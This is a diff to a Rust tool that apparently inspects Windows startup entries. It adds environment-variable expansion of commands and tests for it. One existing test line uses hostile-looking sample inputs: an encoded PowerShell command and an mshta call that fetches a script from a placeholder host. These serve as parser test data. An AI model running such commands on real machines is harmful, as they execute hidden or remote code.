@@ -73,6 +73,11 @@ pub fn unfolded(text: &str) -> String {
     out
 }
 
+/// A command as Windows starts it.
+fn whole(command: &str) -> String {
+    unfolded(command)
+}
+
 /// The program in a command line: in quotes, or up to its ".exe".
 pub fn program_of(command: &str) -> String {
     let command = command.trim();
@@ -122,7 +127,7 @@ pub fn entries() -> Vec<Entry> {
     ]
     .into_iter()
     .flatten()
-    .map(|(place, name, command)| Entry { on: is_on(mark(place, &name).as_deref()), place, name, command })
+    .map(|(place, name, command)| Entry { on: is_on(mark(place, &name).as_deref()), place, name, command: whole(&command) })
     .collect()
 }
 
@@ -218,6 +223,13 @@ mod tests {
         assert_eq!(of(r#"powershell -WindowStyle Hidden -File "D:\go on.ps1""#).as_deref(), Some(r"D:\go on.ps1"));
         assert_eq!(of(r"cmd /c start C:\x\run.bat").as_deref(), Some(r"C:\x\run.bat"));
         assert_eq!((of("powershell -enc SQBFAFgA"), of("mshta http://x.example/a"), of("")), (None, None, None), "it isn't said that Microsoft stands for it");
+    }
+
+    #[test]
+    fn what_stands_for_a_folder_of_windows_is_put_in_its_place() {
+        let windows = std::env::var("WINDIR").unwrap();
+        assert_eq!(program_of(&whole(r"%windir%\system32\SecurityHealthSystray.exe")), format!(r"{windows}\system32\SecurityHealthSystray.exe"));
+        assert_eq!(whole(r"C:\100% sure\a.exe"), r"C:\100% sure\a.exe", "a name may have that sign");
     }
 
     #[test]
